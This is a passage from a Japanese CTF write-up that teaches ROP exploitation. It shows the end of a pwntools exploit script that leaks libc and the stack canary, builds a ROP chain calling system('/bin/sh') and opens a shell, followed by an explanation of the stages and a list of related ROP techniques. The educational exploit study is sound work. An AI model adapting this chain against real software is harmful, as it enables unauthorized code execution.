+leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(r[:l].</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">().</span><span style="color:var(--astro-code-token-function)">split</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">" "</span><span style="color:var(--astro-code-token-punctuation)">)[</span><span style="color:var(--astro-code-token-constant)">5</span><span style="color:var(--astro-code-token-punctuation)">],</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_libc_base <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">029d90</span>
+leaked_canary <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(r[:l].</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">().</span><span style="color:var(--astro-code-token-function)">split</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">" "</span><span style="color:var(--astro-code-token-punctuation)">)[</span><span style="color:var(--astro-code-token-constant)">6</span><span style="color:var(--astro-code-token-punctuation)">],</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+pop_rdi_ret <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bbea1</span>
+binsh_addr <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1d8678</span>
+ret <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bc065</span>
+system_addr <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">50d70</span>
+
+<span style="color:var(--astro-code-token-comment)"># Second stage</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">flat</span><span style="color:var(--astro-code-token-punctuation)">(</span>
+<span style="color:var(--astro-code-token-punctuation)">    </span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+<span style="color:var(--astro-code-token-punctuation)">    pop_rdi_ret,</span>
+<span style="color:var(--astro-code-token-punctuation)">    binsh_addr,</span>
+<span style="color:var(--astro-code-token-punctuation)">    ret,</span>
+<span style="color:var(--astro-code-token-punctuation)">    system_addr,</span>
+<span style="color:var(--astro-code-token-punctuation)">    </span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"B"</span><span style="color:var(--astro-code-token-keyword)">*0x</span><span style="color:var(--astro-code-token-constant)">10</span>
+<span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Third stage</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">flat</span><span style="color:var(--astro-code-token-punctuation)">(</span>
+<span style="color:var(--astro-code-token-punctuation)">    </span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">30</span><span style="color:var(--astro-code-token-keyword)">-0x</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">),</span>
+<span style="color:var(--astro-code-token-punctuation)">    leaked_canary,</span>
+<span style="color:var(--astro-code-token-punctuation)">    </span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"B"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+<span style="color:var(--astro-code-token-punctuation)">    pop_rdi_ret</span>
+<span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">clean</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">interactive</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+</code></pre>
+<p>First stage では、libc のベースアドレスと Canary のリークを行っています。</p>
+<p>そして、続く Second Stage では、$RBP-0x28 以降の領域に ROP Chain を埋め込んだ後、意図的に Canary を破壊しています。</p>
+<p>最後の Third Stage では、1 つだけ埋め込める ROP Gadget に <code>pop rdi; ret</code> を使用することで、$RBP+0x10 のスタックをトップから取り除き、$RBP-0x28 以降の領域に埋め込んだ ROP Chain を実行することで Shell を取得しています。</p>
+<p>これで、ROP を使用して Shell と Flag を取得することができました。</p>
+<h2 id="その他の-rop-テクニック">その他の ROP テクニック</h2>
+<h3 id="rbp-の置き換えによる-rop-テクニック">RBP の置き換えによる ROP テクニック</h3>
+<p><code>pop rbp</code> を利用して RBP を置き換えることで <code>pop rdi</code> のガジェットがない状況でも RDI を制御するテクニック。</p>
+<p><code>pop rbp</code> を使う場合には leave の扱いに注意が必要。</p>
+<p>参考：<a href="/ctf-imaginary-ctf-2024">Imaginary CTF 2024 - ropity</a></p>
+<h3 id="shell-code-の埋め込み">Shell Code の埋め込み</h3>
+<p>ROP を使用して任意の Shell Code をメモリ空間に埋め込むテクニック。</p>
+<p>参考：<a href="/ctf-pwn-gachi-rop">よちよち CTFer の Pwn 超入門 2 - seccomp の回避と Shell Code の基礎 編-</a></p>
+<h2 id="まとめ">まとめ</h2>
+<p>最近 Rev に行き詰まりを感じていたので本格的に Pwn の勉強を始めました。</p>
+<p>時間をかけて FSB や ROP に取り組むことで今後に応用できる知見を得られたように思います。</p>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>コメント</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>コメントの投稿には GitHub へのログインが必要です。</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="ctf-pwn-og" data-strict="1" data-lang="ja" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="著者プロフィール" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>リバースエンジニアは廃業しローカル LLM 屋を目指しています。WinDbg と AntiVirus が好き。</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="記事を検索" data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="キーワード" placeholder="記事タイトル・概要・タグを検索"><form method="dialog"><button class="icon-button" aria-label="閉じる"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
